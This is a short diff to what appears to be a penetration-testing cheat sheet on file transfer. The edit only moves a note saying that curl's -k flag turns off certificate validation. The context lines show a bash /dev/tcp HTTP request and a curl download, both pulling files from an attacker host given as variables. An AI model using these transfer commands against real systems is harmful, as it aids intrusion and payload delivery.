@@ -63,6 +63,8 @@ bash -c '{ echo -ne "GET $ATT_PATH$RFILE HTTP/1.0\r\nHost: $ATT_HOST:$ATT_PORT\r
 
 TESTED ON: Kali 2023.2
 
+**NOTE**: `-k` disables X.509 certificate validation
+
 ### (HTTP)
 
 **1. [CLIENT] open terminal session**
@@ -116,8 +118,6 @@ export RFILE=testfile_200MB;
 ```
 curl -k https://$ATT_HOST:$ATT_PORT$ATT_PATH$RFILE -o $PWD/$RFILE; md5sum $PWD/$RFILE;
 ```
-
-**NOTE**: `-k` disables X.509 certificate validation
 
 ## `lwp-download` (HTTP)
 
